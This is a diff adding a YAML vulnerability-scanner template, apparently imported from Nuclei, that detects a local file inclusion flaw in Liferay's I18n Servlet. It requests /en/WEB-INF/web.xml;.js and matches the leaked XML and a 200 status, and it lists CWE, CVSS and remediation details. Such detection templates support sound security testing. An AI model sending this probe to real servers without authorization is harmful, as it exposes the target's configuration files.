@@ -1,0 +1,39 @@
+id: liferay-resource-leak
+name: Liferay - Local File Inclusion
+author: DhiyaneshDk
+severity: high
+description: Liferay is vulnerable to local file inclusion in the I18n Servlet because it leaks information via sending an HTTP request to /[language]/[resource];.js (also .jsp works).
+tags:
+- liferay
+- lfi
+- j2ee
+- vuln
+- nuclei
+references:
+- https://github.com/ilmila/J2EEScan/blob/master/src/main/java/burp/j2ee/issues/impl/LiferayI18nServletResourceLeaks.java
+info:
+  cwe-id: CWE-22
+  cvss-score: 7.5
+  cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+  remediation: Update Liferay to the latest version
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /en/WEB-INF/web.xml;.js
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - <web-app id=
+    - <?xml
+  - type: word
+    part: header
+    words:
+    - application/xml
+    case-insensitive: true
+  - type: status
+    status:
+    - 200
